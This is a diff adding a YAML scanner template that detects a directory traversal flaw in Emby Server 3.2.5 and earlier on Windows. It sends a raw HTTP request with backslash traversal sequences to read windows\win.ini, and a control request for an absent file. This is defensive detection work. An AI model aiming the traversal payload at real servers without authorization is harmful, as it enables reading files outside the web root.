@@ -1,0 +1,85 @@
+# Emby Server <= 3.2.5 (Windows) — directory traversal through /emby/swagger-ui/ (no CVE)
+#
+# GET /emby/swagger-ui/..\..\..\windows\win.ini serves a file outside the swagger-ui directory because the server resolves
+# backslash sequences in the URL path on Windows.
+#
+# Detection (QoD 75, category file-read): a verbatim HTTP/1.0 GET (tcp_connect, so the backslashes go out untouched) asks for
+# windows\win.ini and the reply must carry the "; for 16-bit app support" marker or a [fonts] section. Control: the same
+# request for an absent file must NOT return it, so a server that answers every request with file content is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_emby_media_dir_trav_win.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: 38c28a8a-ce95-4eeb-b2fd-603c19bd4a85
+name: "Emby Server swagger-ui directory traversal (Windows)"
+description: |
+  The swagger-ui path of the Emby media server on Windows resolves backslash sequences in the request path, so a
+  remote attacker can read files outside the web directory, such as windows\win.ini.
+
+  The test requests /emby/swagger-ui/ followed by backslash traversal sequences to windows\win.ini and reports the
+  server when the file content (the "; for 16-bit app support" line or a [fonts] section) comes back, while the same
+  request for an absent file returns none. Only a world-readable file is read; nothing is changed on the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [emby, media-server, directory-traversal, windows, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) + ".ini" }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /emby/swagger-ui/..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /emby/swagger-ui/..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\windows\\{{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let hit_p = pb.starts_with("HTTP/1.") && (pb.contains("; for 16-bit app support") || pb.contains("[fonts]"));
+      let ctl_dirty = cb.contains("; for 16-bit app support") || cb.contains("[fonts]");
+      #{ hit: hit_p && c.connected == true && !ctl_dirty }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Emby Server swagger-ui directory traversal (Windows)"
+        description: "The Emby swagger-ui path returned the content of windows\\win.ini selected with backslash traversal sequences, while the same request for an absent file returned none."
+        remediation: "Update Emby Server to a release newer than 3.2.5 and do not expose it to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "/emby/swagger-ui/<backslash traversal>windows\\win.ini returned the file content"
+      stop: true
